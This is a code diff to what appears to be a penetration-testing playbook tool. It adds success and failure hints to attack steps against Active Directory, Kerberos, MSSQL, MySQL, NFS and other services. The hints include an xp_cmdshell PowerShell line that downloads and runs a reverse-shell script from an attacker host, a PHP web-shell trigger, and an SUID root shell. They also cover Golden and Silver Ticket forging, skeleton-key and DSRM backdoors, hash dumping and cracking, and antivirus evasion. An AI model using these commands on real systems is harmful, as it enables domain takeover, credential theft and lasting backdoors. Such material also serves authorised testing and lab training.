@@ -43,6 +43,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "User must have `Replicating Directory Changes` rights (Domain Admins, Enterprise Admins, or delegated sync accounts)."
         ],
+        "ifSuccess": "Domain-wide compromise! Captured Administrator and krbtgt NTLM hashes.",
+        "ifFailure": "Insufficient replication privileges. Check BloodHound for ACL abuse paths to Domain Admin.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -81,6 +83,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Passing the LM hash; place a colon before the 32-character NTLM hash: `-hashes :31d6cfe...`."
         ],
+        "ifSuccess": "Interactive Administrator shell spawned over WMI!",
+        "ifFailure": "WMI blocked. Try `impacket-psexec` or `evil-winrm -H {{HASH}}`.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -143,6 +147,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Turn off `SMB = Off` and `HTTP = Off` in `/etc/responder/Responder.conf` if using ntlmrelayx instead."
         ],
+        "ifSuccess": "NetNTLMv2 hash captured! Crack with Hashcat mode 5600.",
+        "ifFailure": "No broadcast traffic. Trigger artificial SMB traffic with `xp_dirtree` or browser UNC paths.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -182,6 +188,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Standard user must have permission to create a machine account (`MachineAccountQuota` > 0)."
         ],
+        "ifSuccess": "Full Domain Controller takeover! Dumped all domain credentials.",
+        "ifFailure": "Domain Controller is patched (post-Nov 2021 update). Test AD CS or DCSync.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -219,6 +227,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Request TGT with `gettgtpkinit.py` using the base64 certificate to get DC Kerberos ticket."
         ],
+        "ifSuccess": "Domain Controller certificate acquired! Generate Golden Ticket with krbtgt.",
+        "ifFailure": "EPA (Extended Protection for Authentication) enabled on AD CS or MS-EFSRPC filtered.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -284,6 +294,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not supplying `-dc-ip` if DNS is unable to resolve Domain Controller FQDN."
         ],
+        "ifSuccess": "Vulnerable ESC template found! Request administrative certificate.",
+        "ifFailure": "No ESC1-ESC4 templates found. Check Web Enrollment NTLM relay (ESC8).",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/"
         ],
@@ -324,6 +336,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ensure template name and CA name match exact casing from `certipy find` output."
         ],
+        "ifSuccess": "`administrator.pfx` certificate generated! Authenticate via PKINIT / Pass-the-Certificate.",
+        "ifFailure": "Certificate enrollment rejected (Approval required). Check ESC8 relay.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/"
         ],
@@ -363,6 +377,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Sync your clock with the DC if Kerberos rejects timestamp."
         ],
+        "ifSuccess": "Domain Administrator NTLM hash dumped! Full domain compromise.",
+        "ifFailure": "PKINIT not supported on DC. Use certificate with Schannel LDAP binding.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/"
         ],
@@ -404,6 +420,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Requires functional KDC PKINIT support on the Domain Controller."
         ],
+        "ifSuccess": "Shadow credentials injected and target account hash retrieved! Proceed to DCSync.",
+        "ifFailure": "Write permission missing on target object. Check BloodHound for ACL write paths.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/"
         ],
@@ -470,6 +488,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ensure DNS resolution for domain FQDN or specify `-ns <DC_IP>` and `-dc <DC_IP>`."
         ],
+        "ifSuccess": "BloodHound ZIP archive generated. Import into Neo4j/BloodHound GUI for graph analysis.",
+        "ifFailure": "LDAP authentication failed or LDAPS required. Check credentials or try `-s` for SSL LDAP.",
         "references": [
           "https://github.com/SpecterOps/BloodHound",
           "https://wadcoms.github.io/"
@@ -510,6 +530,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Windows Defender may block SharpHound. Use memory injection, PowerShell reflection, or obfuscated builds."
         ],
+        "ifSuccess": "Comprehensive session and group relationship data extracted. Transfer `bh_data.zip` to attacker system.",
+        "ifFailure": "Antivirus intercepted or restricted user cannot query domain. Check Defender logs.",
         "references": [
           "https://bloodhound.readthedocs.io/"
         ],
@@ -547,6 +569,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "BloodHound node names are uppercase (e.g. `USER@DOMAIN.LOCAL`)."
         ],
+        "ifSuccess": "Actionable attack path identified! Execute specific ACL abuse or session takeover.",
+        "ifFailure": "No direct path from current user. Expand search to all Kerberoastable or AS-REP roastable accounts.",
         "references": [
           "https://bloodhound.readthedocs.io/en/latest/data-analysis/cypher-query-language.html"
         ],
@@ -584,6 +608,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ensure you have write permission on the target group object or WriteDacl."
         ],
+        "ifSuccess": "Current user added to Domain Admins! Relog or request new TGT.",
+        "ifFailure": "Insufficient permissions. Check BlooHound for intermediary objects (e.g. nested group memberships).",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -645,6 +671,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Accounts configured for Unconstrained delegation will store incoming user TGTs in LSASS."
         ],
+        "ifSuccess": "Delegation accounts identified! Select appropriate attack vector below.",
+        "ifFailure": "No classic delegation configured. Test Resource-Based Constrained Delegation (RBCD).",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -683,6 +711,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "`MachineAccountQuota` in Active Directory must be greater than 0."
         ],
+        "ifSuccess": "Administrator ticket saved to `Administrator.ccache`! Inject ticket: `export KRB5CCNAME=Administrator.ccache && impacket-wmiexec -k -no-pass {{TARGET_COMPUTER}}`.",
+        "ifFailure": "Write permission missing on target computer object.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -722,6 +752,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Account must have `TRUSTED_TO_AUTHENTICATE_FOR_DELEGATION` (Protocol Transition) or require forwardable TGT."
         ],
+        "ifSuccess": "Service ticket forged! Use with `export KRB5CCNAME=Administrator.ccache && impacket-psexec -k -no-pass {{TARGET}}`.",
+        "ifFailure": "Account not allowed to delegate to target SPN.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -754,6 +786,10 @@ export const PLAYBOOKS: Playbook[] = [
         88,
         389,
         445
+      ],
+      "requiresShell": true,
+      "os": [
+        "windows"
       ]
     },
     "tags": [
@@ -787,6 +823,8 @@ export const PLAYBOOKS: Playbook[] = [
           "Requires DA / SYSTEM shell on the Domain Controller directly.",
           "Resets on Domain Controller reboot."
         ],
+        "ifSuccess": "Master password `mimikatz` is now active for all domain users via NTLM and Kerberos.",
+        "ifFailure": "LSASS protected by RunAsPPL or EDR blocked in-memory patching.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/skeleton-key"
         ],
@@ -802,6 +840,10 @@ export const PLAYBOOKS: Playbook[] = [
             88,
             389,
             445
+          ],
+          "requiresShell": true,
+          "os": [
+            "windows"
           ]
         }
       },
@@ -823,6 +865,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Wait up to 60 minutes for SDProp process to cycle or force SDProp via LDAP trigger."
         ],
+        "ifSuccess": "Unprivileged user will automatically regain full control of all Protected Groups (Domain Admins, Enterprise Admins).",
+        "ifFailure": "Insufficient permissions to modify AdminSDHolder container.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -838,6 +882,10 @@ export const PLAYBOOKS: Playbook[] = [
             88,
             389,
             445
+          ],
+          "requiresShell": true,
+          "os": [
+            "windows"
           ]
         }
       },
@@ -859,6 +907,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Must set `DsrmAdminLogonBehavior=2` in registry or DSRM login is only allowed when booting into DSRM safe mode."
         ],
+        "ifSuccess": "DSRM admin backdoor active. Authenticate via `evil-winrm -u Administrator -H <HASH> -i <DC_IP>`.",
+        "ifFailure": "Registry modification restricted by local policy.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/dsrm-persistence"
         ],
@@ -874,6 +924,10 @@ export const PLAYBOOKS: Playbook[] = [
             88,
             389,
             445
+          ],
+          "requiresShell": true,
+          "os": [
+            "windows"
           ]
         }
       },
@@ -895,6 +949,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Requires domain trust or schema-level privileges if done across trusts."
         ],
+        "ifSuccess": "Target standard user now possesses Domain Admin token privileges when logging in!",
+        "ifFailure": "DC Auditing or protected account restriction.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -910,6 +966,10 @@ export const PLAYBOOKS: Playbook[] = [
             88,
             389,
             445
+          ],
+          "requiresShell": true,
+          "os": [
+            "windows"
           ]
         }
       }
@@ -958,6 +1018,8 @@ export const PLAYBOOKS: Playbook[] = [
           "Domain SID must be obtained from user account `whoami /user` or `lookupsid.py`.",
           "SPN format must match target service hostname exactly (e.g. `cifs/target.corp.local` or `MSSQLSvc/db.corp.local:1433`)."
         ],
+        "ifSuccess": "Silver Ticket `Administrator.ccache` generated! Set `KRB5CCNAME` and use ticket.",
+        "ifFailure": "Invalid service hash or mismatched domain SID. Validate with `lookupsid.py`.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/silver-ticket",
           "https://github.com/fortra/impacket"
@@ -1000,6 +1062,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "RC4 requires NTLM hash of the computer account (e.g. `DC01$`) or service account, NOT the administrator account."
         ],
+        "ifSuccess": "Ticket injected! Access target service immediately with `dir \\\\\\\\dc.corp.local\\\\c$`.",
+        "ifFailure": "Verify SPN service name matches target (cifs, http, mssql, host, wsman).",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -1039,6 +1103,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "krbtgt hash must be acquired via DCSync (`secretsdump.py`)."
         ],
+        "ifSuccess": "Golden Ticket generated! Authenticate against any domain service for up to 10 years.",
+        "ifFailure": "Ensure correct domain SID format and krbtgt NTLM hash.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/golden-ticket"
         ],
@@ -1077,6 +1143,8 @@ export const PLAYBOOKS: Playbook[] = [
           "Target must be referenced by FQDN (e.g. `dc.corp.local`), NOT by raw IP, when using Kerberos authentication.",
           "Ensure system time is synchronized with DC within 5 minutes (`sudo rdate -n <DC_IP>` or `ntpdate`)."
         ],
+        "ifSuccess": "Authenticated via Kerberos ticket! Run `psexec.py -k -no-pass` or `smbexec.py -k -no-pass` for interactive SYSTEM shell.",
+        "ifFailure": "Time skew error or FQDN not in `/etc/hosts`. Add `<DC_IP> <DOMAIN> <DC_HOSTNAME>.<DOMAIN>` to `/etc/hosts`.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -1141,6 +1209,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Pass full LM:NTLM format (e.g. `aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0`) or just 32-char NT hash."
         ],
+        "ifSuccess": "Remote execution verified! Proceed to spawn interactive shell via `psexec.py`, `wmiexec.py`, or `evil-winrm`.",
+        "ifFailure": "Access denied or UAC token filtering (`LocalAccountTokenFilterPolicy=0`). Try built-in RID 500 Administrator account.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -1180,6 +1250,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "WMI requires TCP port 135 and dynamic RPC high ports (49152-65535) open on firewall."
         ],
+        "ifSuccess": "Semi-interactive command shell established on target system!",
+        "ifFailure": "RPC ports blocked by firewall. Fall back to SMB-based `smbexec.py` or WinRM.",
         "references": [
           "https://github.com/fortra/impacket"
         ],
@@ -1220,6 +1292,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Target must allow incoming DCOM requests and account must have administrative rights."
         ],
+        "ifSuccess": "Interactive DCOM shell obtained!",
+        "ifFailure": "DCOM disabled or blocked. Try `-object ShellWindows` or `ShellBrowserWindow`.",
         "references": [
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/lateral-movement-dcom"
         ],
@@ -1260,6 +1334,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Task Scheduler service must be running and clock synchronized."
         ],
+        "ifSuccess": "Code executed as NT AUTHORITY\\SYSTEM! Drop reverse shell payload for persistence.",
+        "ifFailure": "Remote Task Scheduler RPC interface blocked.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -3632,6 +3708,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not testing all discovered domain variants (e.g. `box.htb`, `corp.local`)."
         ],
+        "ifSuccess": "Zone transfer succeeded! Add all discovered subdomains to `/etc/hosts` and target web apps.",
+        "ifFailure": "AXFR transfer refused. Proceed to active subdomain and virtual host fuzzing.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-dns"
         ],
@@ -3660,6 +3738,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Forgetting `-fs` filter size flag; default response sizes will flood terminal with false positives."
         ],
+        "ifSuccess": "Subdomains discovered! Add to `/etc/hosts`: `echo \"{{TARGET}} admin.{{DOMAIN}} dev.{{DOMAIN}}\" >> /etc/hosts`.",
+        "ifFailure": "No new subdomains. Check standard HTTP web directories on port 80/443.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-dns"
         ],
@@ -3688,6 +3768,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Skipping SRV records which identify Domain Controllers, Kerberos, and LDAP servers."
         ],
+        "ifSuccess": "Discovered critical internal services and Active Directory domain controllers.",
+        "ifFailure": "No additional records. Continue to HTTP or Active Directory enumeration.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-dns"
         ],
@@ -3736,6 +3818,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If `finger @target` is disabled, query individual candidate usernames (`finger root@target`)."
         ],
+        "ifSuccess": "Valid system users discovered! Save list for password spraying.",
+        "ifFailure": "Service disabled or filtered. Proceed to other open services.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-finger"
         ],
@@ -3785,6 +3869,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not testing with an email string like `anonymous@corp.local` as the password."
         ],
+        "ifSuccess": "Anonymous access granted! Proceed to recursive file download and inspect sensitive documents.",
+        "ifFailure": "Anonymous access rejected. Proceed to NSE vulnerability scans and credential spraying.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ftp"
         ],
@@ -3820,6 +3906,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Assuming passive mode is default; try active mode if data transfer hangs behind NAT."
         ],
+        "ifSuccess": "Identified exact FTP server version and configuration. Check for known CVE exploits.",
+        "ifFailure": "No immediate vulnerabilities found. Proceed to credential bruteforcing or file download.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ftp"
         ],
@@ -3855,6 +3943,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Missing hidden dotfiles (e.g. `.backup`, `.env`, `.ssh/id_rsa`). Use `ls -la` inside interactive FTP."
         ],
+        "ifSuccess": "Files downloaded! Inspect source code, database configs, and backup archives for credentials.",
+        "ifFailure": "Download blocked or empty folder. Test write permissions to see if web shell upload is possible.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ftp"
         ],
@@ -3889,6 +3979,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Running too many threads (-t 16) causing server rate-limiting; stick to -t 4."
         ],
+        "ifSuccess": "Valid FTP credentials found! Log in and inspect private user home directories.",
+        "ifFailure": "Bruteforce unsuccessful. Pivot to other open service ports.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ftp"
         ],
@@ -3942,6 +4034,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "IPMI runs on UDP; use `nmap -sU`."
         ],
+        "ifSuccess": "IPMI 2.0 detected! Proceed to RAKP hash dumping.",
+        "ifFailure": "Port closed or not IPMI. Check other services.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/623-udp-ipmi"
         ],
@@ -3969,6 +4063,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Test common default BMC accounts: `root`, `ADMIN`, `Administrator`, `calvin`."
         ],
+        "ifSuccess": "RAKP hash dumped! Crack with Hashcat mode 7300: `hashcat -m 7300 ipmi.hashes rockyou.txt -O`.",
+        "ifFailure": "RAKP flaw mitigated. Test default vendor passwords: `root:calvin` (Dell) or `ADMIN:ADMIN` (Supermicro).",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/623-udp-ipmi"
         ],
@@ -4022,6 +4118,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not syncing your machine time with the Domain Controller (`sudo ntpdate {{TARGET}}`); Kerberos fails if clock skew > 5 mins."
         ],
+        "ifSuccess": "Valid users discovered! Save list to `users.txt` and proceed to AS-REP Roasting.",
+        "ifFailure": "Clock skew error or domain unreachable. Ensure `/etc/hosts` has `{{TARGET}} {{DOMAIN}}`.",
         "references": [
           "https://wadcoms.github.io/",
           "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology"
@@ -4057,6 +4155,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Forgetting to run this check before having credentials; AS-REP Roasting works completely unauthenticated."
         ],
+        "ifSuccess": "AS-REP hash extracted! Crack with Hashcat mode 18200: `hashcat -m 18200 asrep.hashes rockyou.txt`.",
+        "ifFailure": "No accounts with Pre-Auth disabled. Proceed to Kerberoasting once valid user credentials are obtained.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4093,6 +4193,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not testing with domain-joined guest account if no user credentials are known."
         ],
+        "ifSuccess": "TGS hash captured! Crack with Hashcat mode 13100: `hashcat -m 13100 kerberoast.hashes rockyou.txt -r best64.rule`.",
+        "ifFailure": "No SPNs found or account credentials invalid. Check LDAP descriptions or SMB shares.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4130,6 +4232,8 @@ export const PLAYBOOKS: Playbook[] = [
           "If NetExec fails, fallback to standalone script: `python3 timeroast.py --dc-ip {{TARGET}} -r 500-2000 -outputfile timeroast.hashes`.",
           "W32Time uses UDP port 123; ensure UDP traffic to the DC is not filtered."
         ],
+        "ifSuccess": "MS-SNTP hash captured! Crack with Hashcat mode 31300: `hashcat -m 31300 timeroast.hashes rockyou.txt -r best64.rule`.",
+        "ifFailure": "Target DC does not support W32Time authentication or UDP port 123 is closed.",
         "references": [
           "https://github.com/Secarma/timeroast",
           "https://hashcat.net/wiki/doku.php?id=example_hashes"
@@ -4168,6 +4272,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Using IP instead of Hostname/FQDN; Kerberos ticket verification strictly requires hostname matching."
         ],
+        "ifSuccess": "Administrator SYSTEM shell spawned via Kerberos ticket delegation!",
+        "ifFailure": "Ticket expired or clock skew. Check ticket lifetime with `klist`.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4226,6 +4332,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not specifying `-x` for simple anonymous authentication."
         ],
+        "ifSuccess": "Identified Base DN (`DC=corp,DC=local`). Proceed to anonymous object dump.",
+        "ifFailure": "Anonymous RootDSE disabled. Try authenticated query with discovered credentials.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4264,6 +4372,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not inspecting `domain_users.html` for password notes written in user description fields."
         ],
+        "ifSuccess": "Domain dumped! Inspect `domain_users.html` and `domain_groups.html` in browser.",
+        "ifFailure": "Anonymous binding disabled. Use authenticated NetExec LDAP queries.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4300,6 +4410,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Skipping computer account descriptions; service account passwords are often stored there."
         ],
+        "ifSuccess": "Discovered plaintext credential! Test credential against SMB, WinRM, and SSH.",
+        "ifFailure": "No passwords in descriptions. Proceed to LAPS or BloodHound collection.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4336,6 +4448,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "User must have Read permissions on LAPS attributes; usually Delegated Admins or HelpDesk."
         ],
+        "ifSuccess": "LAPS Administrator password recovered! Use WinRM/SMB to login as local Administrator.",
+        "ifFailure": "Access Denied on LAPS attributes. Proceed to BloodHound attack path mapping.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4374,6 +4488,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Using an unresolvable domain name; ensure `{{DOMAIN}}` points to `{{TARGET}}` in `/etc/hosts`."
         ],
+        "ifSuccess": "BloodHound data collected! Import zip into BloodHound and check \"Shortest Paths to Domain Admins\".",
+        "ifFailure": "Kerberos authentication issue. Ensure system time is synchronized with DC.",
         "references": [
           "https://wadcoms.github.io/"
         ],
@@ -4432,6 +4548,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not inspecting TLS certificates on port 993/995 for additional virtual hostnames."
         ],
+        "ifSuccess": "Internal domain and DC hostname recovered! Update target domain name.",
+        "ifFailure": "NTLM auth not enabled. Proceed to interactive login.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-pop"
         ],
@@ -4464,6 +4582,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "To read specific email messages, use `curl \"pop3://{{TARGET}}/1\" -u \"{{USERNAME}}:{{PASSWORD}}\"`."
         ],
+        "ifSuccess": "Emails accessed! Download all messages and inspect for credentials.",
+        "ifFailure": "Authentication failed. Check if SSL/TLS is required (`pop3s://`).",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-pop"
         ],
@@ -4497,6 +4617,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Commands in IMAP require a tag prefix (e.g. `1 LOGIN`, `2 SELECT INBOX`)."
         ],
+        "ifSuccess": "IMAP session established! Dump all user inboxes.",
+        "ifFailure": "Login rejected. Verify credentials.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-imap"
         ],
@@ -4548,6 +4670,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not testing Windows Authentication (`-d {{DOMAIN}} --windows-auth`) vs SQL Server Authentication."
         ],
+        "ifSuccess": "MSSQL Authentication valid! If marked `(Pwn3d!)`, you have sysadmin rights to execute xp_cmdshell.",
+        "ifFailure": "Login failed. Try `sa` with empty password or test default application passwords.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server"
         ],
@@ -4577,6 +4701,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Omitting `-windows-auth` when using Active Directory domain credentials."
         ],
+        "ifSuccess": "Connected to MSSQL prompt! Run `SELECT @@version;` and check sysadmin role membership.",
+        "ifFailure": "Connection rejected. Verify domain context or SQL Server Auth format.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server"
         ],
@@ -4608,6 +4734,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "User must have `sysadmin` role or EXECUTE permission on `xp_cmdshell` stored procedure."
         ],
+        "ifSuccess": "Command executed! Spawn a reverse shell: `xp_cmdshell \"powershell -c IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST|10.10.14.2}}:8000/shell.ps1')\"`",
+        "ifFailure": "Permission denied on sp_configure. Try stealing NetNTLMv2 hash with xp_dirtree.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server"
         ],
@@ -4637,6 +4765,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Starting the command before running `sudo responder -I tun0 -v` on your Kali machine."
         ],
+        "ifSuccess": "NetNTLMv2 hash captured in Responder! Crack with Hashcat mode 5600.",
+        "ifFailure": "Outbound SMB blocked by firewall. Check internal linked database servers.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server"
         ],
@@ -4686,6 +4816,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "By default MySQL only binds to 127.0.0.1; if exposed externally, check for default `root` or `admin` accounts."
         ],
+        "ifSuccess": "Remote access permitted! Connect using MySQL CLI.",
+        "ifFailure": "Connection rejected (Host is not allowed to connect). Look for SQLi or local port forwarding.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mysql"
         ],
@@ -4714,6 +4846,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "MySQL 5.7+ uses `authentication_string` column instead of legacy `password`."
         ],
+        "ifSuccess": "Hashes extracted! Crack MySQL hashes with Hashcat mode 300: `hashcat -m 300 mysql.hashes rockyou.txt`.",
+        "ifFailure": "Access denied. Check web application configuration files for hardcoded database credentials.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mysql"
         ],
@@ -4741,6 +4875,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Requires `secure_file_priv` to be empty in MySQL server configuration (`SELECT @@secure_file_priv;`)."
         ],
+        "ifSuccess": "Web shell written! Trigger commands via `curl \"{{TARGET_URL}}/shell.php?cmd=id\"`.",
+        "ifFailure": "secure_file_priv restriction or directory not writable. Read files with `LOAD_FILE(\"/etc/passwd\")`.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-mysql"
         ],
@@ -4791,6 +4927,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If `showmount` fails, scan with `nmap -sV -p 111,2049 --script nfs-showmount,nfs-ls {{TARGET}}`."
         ],
+        "ifSuccess": "NFS shares identified! Proceed to mount the exported directory locally.",
+        "ifFailure": "No exports shared or filtered. Check firewall rules.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/nfs-service-pentesting"
         ],
@@ -4819,6 +4957,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Forgetting `-o nolock`; older NFS servers hang without nolock option over VPN."
         ],
+        "ifSuccess": "NFS mounted! Browse `/mnt/target_nfs` and search for id_rsa, database dumps, and credentials.",
+        "ifFailure": "Permission denied (access restricted by IP). Check other interfaces or subnet IPs.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/nfs-service-pentesting"
         ],
@@ -4847,6 +4987,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "On the target machine, execute with `./rootbash -p` to preserve root SUID privileges."
         ],
+        "ifSuccess": "SUID binary written! On target run `/path/to/share/rootbash -p` for instant root shell.",
+        "ifFailure": "Root squashed (nobody:nogroup). Check for user UID spoofing (`useradd -u <target_uid>`).",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/nfs-service-pentesting"
         ],
@@ -4899,6 +5041,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "NTP runs exclusively over UDP; remember `-sU` flag in Nmap."
         ],
+        "ifSuccess": "NTP service details identified! If Windows Time Service or Active Directory DC, proceed to Timeroasting.",
+        "ifFailure": "UDP port 123 closed or filtered by firewall.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ntp"
         ],
@@ -4929,6 +5073,8 @@ export const PLAYBOOKS: Playbook[] = [
           "If authenticated credentials are known, try `nxc smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast`.",
           "If NetExec timeroast module is unavailable, use `python3 timeroast.py --dc-ip {{TARGET}} -r 500-2000 -outputfile timeroast.hashes`."
         ],
+        "ifSuccess": "MS-SNTP hashes extracted! Proceed to offline cracking with Hashcat mode 31300.",
+        "ifFailure": "Target is not an Active Directory Domain Controller or W32Time authentication is disabled.",
         "references": [
           "https://github.com/Secarma/timeroast",
           "https://wadcoms.github.io/"
@@ -4958,6 +5104,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ensure hash format matches Hashcat mode 31300 (format: `$ntp$1$<salt>$<hash>`)."
         ],
+        "ifSuccess": "Plaintext account password recovered! Use credentials for domain access across SMB, WinRM, or Kerberos.",
+        "ifFailure": "Password not in wordlist. Run mask attack or hybrid rules.",
         "references": [
           "https://hashcat.net/wiki/doku.php?id=example_hashes"
         ],
@@ -5005,6 +5153,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Without a valid SID, login attempts with sqlplus will fail."
         ],
+        "ifSuccess": "SID found! Proceed to password guessing with ODAT.",
